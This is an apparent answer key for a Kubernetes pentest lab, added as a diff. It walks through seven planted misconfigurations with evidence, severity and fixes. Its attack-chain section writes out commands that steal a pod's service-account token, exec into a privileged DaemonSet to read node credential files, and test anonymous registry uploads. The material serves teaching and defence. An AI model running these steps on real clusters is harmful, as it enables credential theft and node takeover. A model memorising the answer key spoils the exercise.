@@ -1,0 +1,258 @@
+Compare this with your own report. Seven issues were planted. Three of them chain from a bug in the public API to root on the node. The commands below assume the two kubeconfig files from the lab:
+
+```bash title="The two identities used below"
+AKC="$PWD/.lab/acme-auditor.kubeconfig"   # identity 1: read-only auditor (lab step 3)
+SKC="$PWD/.lab/acme-stolen.kubeconfig"    # identity 2: payments-api's token, built in the chain section
+```
+
+## Summary
+
+| # | Finding | Severity | OWASP K:2025 |
+|---|---|---|---|
+| 1 | `payments-sa` has every verb on every resource in `acme-payments`, and its token is mounted in the public API pod | Critical | K02, K01 |
+| 2 | `node-log-shipper` DaemonSet is privileged and mounts the node's whole filesystem | High | K01 |
+| 3 | No Pod Security Admission or admission policy covers `acme-payments` | High | K04 |
+| 4 | Ledger database password written in plain text in the `payments-api` Deployment | High | K03 |
+| 5 | No NetworkPolicy; the unauthenticated ledger API answers from any namespace | High | K05 |
+| 6 | `payments-api` runs a mutable `:latest` image from a registry that accepts anonymous uploads | High | K04 (image sources), supply chain |
+| 7 | Containers run as root with no hardened `securityContext` | Medium | K01 |
+
+CIS references below use kube-bench's `cis-2.0` numbering. Check the numbers against CIS Kubernetes Benchmark 2.1.0 before you quote them in a client report.
+
+## The attack chain (findings 1 → 2, or 1 → 3)
+
+```bash title="1. From the foothold: the pod has a token"
+kubectl -n acme-payments exec deploy/payments-api -- ls /var/run/secrets/kubernetes.io/serviceaccount/
+# ca.crt  namespace  token
+```
+
+```bash title="2. Use the pod's token from your Mac (still identity 2)"
+SERVER=$(kubectl config view --minify -o jsonpath='{.clusters[0].cluster.server}')
+kubectl config view --raw --minify -o jsonpath='{.clusters[0].cluster.certificate-authority-data}' | base64 -d > .lab/acme-ca.crt
+kubectl --kubeconfig "$SKC" config set-cluster acme --server="$SERVER" --certificate-authority=.lab/acme-ca.crt --embed-certs
+kubectl --kubeconfig "$SKC" config set-credentials payments-sa --token="$(kubectl -n acme-payments exec deploy/payments-api -- cat /var/run/secrets/kubernetes.io/serviceaccount/token)"
+kubectl --kubeconfig "$SKC" config set-context stolen --cluster=acme --user=payments-sa --namespace=acme-payments
+kubectl --kubeconfig "$SKC" config use-context stolen
+rm .lab/acme-ca.crt; chmod 600 "$SKC"
+kubectl --kubeconfig "$SKC" auth can-i --list | head -2
+# *.*   []   []   [*]          <- every verb on every resource in acme-payments
+kubectl --kubeconfig "$SKC" auth can-i list pods -n default
+# no                          <- the boundary: only this namespace
+```
+
+```bash title="3. Exec into the privileged log shipper and read the node"
+kubectl --kubeconfig "$SKC" exec ds/node-log-shipper -- sh -c 'echo $SHIPPER_CREDENTIALS_FILE; ls /host/etc/kubernetes/'
+# /host/etc/acme/shipper/credentials
+# admin.conf  audit  controller-manager.conf  kubelet.conf  manifests  pki  scheduler.conf  super-admin.conf
+kubectl --kubeconfig "$SKC" exec ds/node-log-shipper -- cat /host/etc/acme/shipper/credentials
+# api_key=CSL{...}            <- the flag: a node-level credential, never stored in the API
+```
+
+**Second route (findings 1 and 3):** with no Pod Security Admission on the namespace, the stolen token can also create its own pod with a `hostPath` volume and read the same file. A server-side dry run proves it without leaving anything behind:
+
+```bash title="Proof without creating anything"
+kubectl --kubeconfig "$SKC" run psa-proof --image=docker.io/library/alpine:3.23 --restart=Never --dry-run=server \
+  --overrides='{"spec":{"containers":[{"name":"psa-proof","image":"docker.io/library/alpine:3.23","securityContext":{"privileged":true},"volumeMounts":[{"name":"h","mountPath":"/host"}]}],"volumes":[{"name":"h","hostPath":{"path":"/"}}]}}'
+# pod/psa-proof created (server dry run)
+```
+
+**Impact for the report:** an attacker who finds a code-execution bug in the public payments API gets root on the node that runs it. From there they can read every pod's data and credentials on that node and the kubelet's credentials. In this lab the only node is also the control plane, so `/etc/kubernetes/admin.conf` is there too, which means the whole cluster. Reading that file would go beyond proving the chain, so the rules of engagement say stop, record that it is reachable, and report it. On a production cluster with separate worker nodes, say which node pool the DaemonSet runs on.
+
+**Cheapest link to break first:** `automountServiceAccountToken: false` on `payments-api`. The app never calls the Kubernetes API, so this one line stops both routes today. Then fix findings 1 to 3 properly.
+
+**Were you seen?** The lab's audit policy records `pods/exec`. The event shows `system:serviceaccount:acme-payments:payments-sa` running `exec` on `node-log-shipper` from the kind network's gateway (your Mac through Docker; for example `172.25.0.1`, check yours with `docker network inspect kind`), not from the `payments-api` pod's IP. The same event names the pod the token is bound to: `user.extra` carries `authentication.kubernetes.io/pod-name` (`payments-api-...`), and its `userAgent` is `kubectl/... (darwin/...)`, not the app. A token bound to one pod, used from an address that is not that pod, is a strong detection signal (OWASP K10).
+
+## 1. Wildcard Role on an automounted token — Critical
+
+**Evidence (auditor):**
+
+```bash
+kubectl --kubeconfig "$AKC" get rolebindings -o wide
+# payments-ops   Role/payments-ops   ...   acme-payments/payments-sa
+kubectl --kubeconfig "$AKC" get role payments-ops -o jsonpath='{.rules}'
+# [{"apiGroups":["*"],"resources":["*"],"verbs":["*"]}]
+kubectl --kubeconfig "$AKC" get deploy payments-api -o jsonpath='{.spec.template.spec.serviceAccountName} automount={.spec.template.spec.automountServiceAccountToken}'
+# payments-sa automount=        <- not set, so the token is mounted
+```
+
+**Severity:** High likelihood (any code execution in an internet-facing app gives the token) × High impact (Secrets, pods/exec and pod creation in the namespace; through finding 2, the node) = **Critical**. OWASP K02 (wildcard and over-broad rights) and K01 (token mounted in a pod that does not need it). CIS 5.1.3 (wildcards), 5.1.6 (token mounting), 5.1.4 (create pods).
+
+**Fix:**
+
+<Compare>
+
+```yaml title="Now"
+rules:
+  - apiGroups: ["*"]
+    resources: ["*"]
+    verbs: ["*"]
+# pod spec: automountServiceAccountToken not set
+```
+
+```yaml title="Fixed"
+rules:   # only if the app really reads its own ConfigMap
+  - apiGroups: [""]
+    resources: [configmaps]
+    resourceNames: [payments-api-config]
+    verbs: [get]
+# pod spec:
+automountServiceAccountToken: false
+```
+
+</Compare>
+
+Check: `kubectl -n acme-payments exec deploy/payments-api -- ls /var/run/secrets/kubernetes.io/serviceaccount/` should fail.
+
+## 2. Privileged DaemonSet with the node's filesystem — High
+
+**Evidence (auditor):**
+
+```bash
+kubectl --kubeconfig "$AKC" get ds node-log-shipper -o jsonpath='{.spec.template.spec.containers[0].securityContext} {.spec.template.spec.volumes}'
+# {"privileged":true} [{"hostPath":{"path":"/","type":"Directory"},"name":"host-root"}]
+```
+
+**Severity:** Medium likelihood on its own (an attacker needs exec in `acme-payments` or a bug in the shipper) × High impact (root on every node it runs on) = **High**. With finding 1 it becomes the Critical chain above. OWASP K01. CIS 5.2.2 (privileged), 5.2.11 (hostPath).
+
+**Fix:** remove it from the application namespace and use the platform team's log agent. If a node agent is really needed, run it in a dedicated namespace, not privileged, mounting only `/var/log/containers` read-only, and give it its credentials as a Secret, not a file on the node.
+
+## 3. No Pod Security Admission or admission policy — High
+
+**Evidence (auditor):**
+
+```bash
+kubectl --kubeconfig "$AKC" get ns acme-payments --show-labels
+# kubernetes.io/metadata.name=acme-payments,owner=training,team=payments   <- no pod-security.kubernetes.io/* labels
+kubectl --kubeconfig "$AKC" get validatingadmissionpolicybindings
+# No resources found
+kubectl --kubeconfig "$AKC" get constraints -o custom-columns=NAME:.metadata.name,NAMESPACES:.spec.match.namespaces
+# Gatekeeper constraints exist, but none matches acme-payments
+```
+
+Plus the server dry run in the chain section: a privileged `hostPath` pod is accepted.
+
+**Severity:** Medium likelihood (needs someone or something with `create pods`, which finding 1 provides) × High impact (node takeover) = **High**. OWASP K04. CIS 5.2.1.
+
+**Fix:** label the namespace, after checking what would break:
+
+```bash title="Ask the API what would be rejected, without changing anything"
+kubectl label --dry-run=server --overwrite ns acme-payments pod-security.kubernetes.io/enforce=baseline
+# Warning: existing pods in namespace "acme-payments" violate the new PodSecurity enforce level "baseline:latest"
+# Warning: node-log-shipper-...: hostPath volumes, privileged
+```
+
+Then enforce `baseline` (and warn on `restricted`), or extend the client's Gatekeeper constraints to the tenant's namespaces.
+
+## 4. Plain-text database password in the Deployment — High
+
+**Evidence (auditor, who cannot read Secrets):**
+
+```bash
+kubectl --kubeconfig "$AKC" get deploy payments-api -o jsonpath='{range .spec.template.spec.containers[0].env[*]}{.name}={.value}{"\n"}{end}'
+# LEDGER_DB_PASSWORD=Acme-…     <- redact in the report
+```
+
+**Severity:** High likelihood (anyone with read on Deployments, which includes the built-in `view` role, every GitOps copy of the manifest, and `env` inside the pod) × Medium impact (the ledger database credential; the database itself was out of scope) = **High**. OWASP K03. CIS 5.4.1.
+
+**Fix:** rotate the password first (it has been exposed). Store it in a Secret, or better an external secret store, and mount it as a file:
+
+<Compare>
+
+```yaml title="Now"
+env:
+  - name: LEDGER_DB_PASSWORD
+    value: "Acme-…"
+```
+
+```yaml title="Fixed"
+volumeMounts:
+  - { name: ledger-db, mountPath: /var/run/secrets/ledger, readOnly: true }
+volumes:
+  - name: ledger-db
+    secret: { secretName: ledger-db }
+```
+
+</Compare>
+
+## 5. No NetworkPolicy; unauthenticated ledger API — High
+
+**Evidence:**
+
+```bash
+kubectl --kubeconfig "$AKC" get networkpolicy -n acme-payments
+# No resources found in acme-payments namespace.
+kubectl -n acme-assessment run probe --image=docker.io/library/alpine:3.23 --image-pull-policy=IfNotPresent --restart=Never -- wget -qO- -T 3 http://ledger.acme-payments.svc.cluster.local:8080
+kubectl -n acme-assessment wait --for=jsonpath='{.status.phase}'=Succeeded pod/probe --timeout=60s
+kubectl -n acme-assessment logs probe; kubectl -n acme-assessment delete pod probe
+# {"service":"ledger","auth":"none","accounts":[{"id":"ACME-000117","holder":"J. Rivera",...
+```
+
+The probe ran in your own namespace, so any pod in any namespace gets the same answer. From the foothold, the registry answers too (finding 6).
+
+**Severity:** High likelihood (any compromised pod anywhere in the shared cluster) × Medium impact (account holders and balances; no write was tested) = **High**. OWASP K05. CIS 5.3.2.
+
+**Fix:** default-deny in the namespace, then allow only what is needed. In the lab this policy made the probe time out while `payments-api` still reached the ledger:
+
+```yaml title="Allow only payments-api to reach the ledger"
+apiVersion: networking.k8s.io/v1
+kind: NetworkPolicy
+metadata: { name: ledger-from-payments-api-only, namespace: acme-payments }
+spec:
+  podSelector: { matchLabels: { app: ledger } }
+  policyTypes: [Ingress]
+  ingress:
+    - from: [{ podSelector: { matchLabels: { app: payments-api } } }]
+      ports: [{ port: 8080 }]
+```
+
+Also add authentication to the ledger API: the network is not an identity.
+
+## 6. Mutable `:latest` image from an open registry — High
+
+**Evidence:**
+
+```bash
+kubectl --kubeconfig "$AKC" get deploy payments-api -o jsonpath='{.spec.template.spec.containers[0].image} pullPolicy={.spec.template.spec.containers[0].imagePullPolicy}'
+# localhost:5000/acme/payments-api:latest pullPolicy=Always
+kubectl -n acme-payments exec deploy/payments-api -- sh -c 'R=http://registry.platform.svc.cluster.local:5000; wget -qO- $R/v2/_catalog; echo; wget -S -qO- --post-data= $R/v2/acme/pentest-proof/blobs/uploads/ 2>&1 | head -1'
+# {"repositories":["acme/payments-api",...]}
+#   HTTP/1.1 202 Accepted      <- an anonymous upload is accepted (plain HTTP, no credentials)
+```
+
+The upload test stays inside `acme/pentest-proof`, as the rules of engagement require; it never touches `acme/payments-api`.
+
+**Severity:** Medium likelihood (needs network reach to the registry, which every pod has because of finding 5) × High impact (whoever pushes a new `acme/payments-api:latest` runs their code as `payments-sa` at the next restart, then uses the chain above) = **High**. OWASP K04 lists restricting which registries images may come from as a policy control; the open registry itself is a supply-chain weakness of the platform. CIS 5.5.1 (image provenance).
+
+**Fix:** pin images by digest (`acme/payments-api@sha256:…`); require authentication for pushes (at the client: Harbor robot accounts per project, immutable tags); add an admission rule that allows only the approved registry and requires digests; sign images and verify the signature at admission.
+
+## 7. Containers run as root without a hardened securityContext — Medium
+
+**Evidence:**
+
+```bash
+kubectl --kubeconfig "$AKC" get deploy payments-api ledger -o jsonpath='{range .items[*]}{.metadata.name}: pod={.spec.template.spec.securityContext} container={.spec.template.spec.containers[0].securityContext}{"\n"}{end}'
+# payments-api: pod={} container=
+# ledger: pod={} container=
+kubectl -n acme-payments exec deploy/payments-api -- id
+# uid=0(root) gid=0(root) ...
+```
+
+**Severity:** Medium likelihood × Medium impact = **Medium**. It does not open a path on its own, but root, a writable filesystem and the default capabilities make every other step easier. OWASP K01. CIS 5.2.7, 5.6.3.
+
+**Fix:**
+
+```yaml title="Container securityContext"
+securityContext:
+  runAsNonRoot: true
+  runAsUser: 10001
+  allowPrivilegeEscalation: false
+  readOnlyRootFilesystem: true
+  capabilities: { drop: [ALL] }
+  seccompProfile: { type: RuntimeDefault }
+```
+
+## What a good report also says
+
+- **Limitations:** Secret values were not read with the auditor identity; the ledger database was out of scope; only the `acme-payments` namespace was assessed.
+- **Created and removed:** the `probe` pod in `acme-assessment`; a registry upload session under `acme/pentest-proof` (nothing was committed); any pod you created with the stolen token.
+- **Credentials handled:** the auditor token (4 hours) and the `payments-api` token. Both files were deleted. Ask Acme to rotate the ledger password and to restart `payments-api` after the fix.
